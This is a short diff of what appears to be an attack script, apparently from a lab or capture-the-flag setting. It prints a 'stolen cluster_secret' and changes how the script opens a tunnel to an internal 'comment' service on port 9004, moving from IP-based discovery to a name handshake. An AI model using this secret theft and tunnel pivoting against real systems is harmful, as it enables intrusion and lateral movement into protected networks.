@@ -67,9 +67,8 @@ def main():
     secret = v.secret
     print("[*] stolen cluster_secret:", secret.decode(errors="replace"))
 
-    cip = R.service_ip(3, "comment")        # org-side discovery; tunnel does the connect
     t.settimeout(8)
-    t.sendall(socket.inet_aton(cip) + struct.pack("!H", 9004))
+    t.sendall(R.name_handshake("comment", 9004))
     st = _recvn(t, 1)
     if st != b"\x00":
         raise RuntimeError("tunnel connect to comment failed: %r" % st)
